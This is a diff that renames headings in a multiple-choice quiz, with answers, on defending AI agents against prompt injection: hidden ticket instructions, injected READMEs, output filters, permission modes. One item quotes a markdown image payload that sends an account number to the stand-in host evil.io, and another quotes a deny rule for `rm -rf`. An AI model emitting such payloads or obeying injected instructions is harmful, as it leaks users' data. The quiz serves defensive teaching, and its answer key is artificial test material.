@@ -2,7 +2,7 @@
 
 Exam style: scenario, one best answer, plausible distractors. Answer before opening each answer. Aim for 9/12.
 
-## Lab 01 · Guard functions
+## Guard functions (topics 2-3)
 
 **Q1.** A support agent reads tickets, can query the CRM and can email anyone. A ticket's hidden text makes it email another customer's record to an outside address. The system prompt already says to ignore instructions found in tickets. Which control most directly closes this path?  
 A. Add delimiters and a stronger warning around ticket text in the prompt.  
@@ -37,7 +37,7 @@ D. It lets the model self-correct by reading its own logs.
 **B.** Logging is detection; prevention needs enforcement. C is wrong for irreversible actions: review after the fact is too late.
 </details>
 
-## Lab 02 · Exfil output filter
+## Exfil output filter (topics 2-3)
 
 **Q4.** Your UI renders the agent's markdown. An injected ticket makes the agent end replies with `![](https://evil.io/p.png?d=<account number>)`. What is the fix?  
 A. Disable the agent's tool calls.  
@@ -61,7 +61,7 @@ D. A regex that flags suspicious query parameters.
 **A.** An allow-list fails closed, so unknown hosts are blocked. B, C and D let a brand-new host through until a feed, score or pattern catches up.
 </details>
 
-## Lab 03 · Trifecta audit
+## Trifecta audit (topic 2)
 
 **Q6.** Which agent is highest risk?  
 A. A web researcher: browses the web, posts summaries to a public Slack channel, no private data.  
@@ -85,7 +85,7 @@ D. It becomes safer, because it has better information.
 **C.** Adding the third leg creates the exploit path. Reading is exactly how private data gets into the context that can then be sent out.
 </details>
 
-## Lab 04 · Tool policy
+## Tool policy (topic 3)
 
 **Q8.** An agent was told in its system prompt never to run destructive shell commands, yet an injected README got it to run one. What is the dependable control?  
 A. A longer prompt with examples of forbidden commands.  
@@ -109,7 +109,7 @@ D. Deny the action, notify, and wait.
 **D.** With nobody to answer, approval gates must fail safe. A, B and C all turn "unknown" into "allowed".
 </details>
 
-## Lab 05 · FP/FN tuning
+## FP/FN tuning (topic 3)
 
 **Q10.** A prompt-injection classifier gates a wire-transfer action. Missing an attack is unacceptable; some false alarms are fine. What do you do?  
 A. Choose the threshold that minimizes false alarms.  
@@ -133,7 +133,7 @@ D. Replace it with a longer system prompt.
 **A.** Too many false positives gets a guardrail bypassed. B removes protection, C worsens it, D swaps a measured control for an unmeasured one.
 </details>
 
-## Lab 06 · Permission modes
+## Permission modes (topic 4)
 
 **Q12.** Your team runs Claude Code in `acceptEdits` mode, and the settings contain a deny rule for `Bash(rm -rf:*)`. A CI job in that mode runs `rm -rf build`. What happens?  
 A. Allowed, because `acceptEdits` approves file changes.  
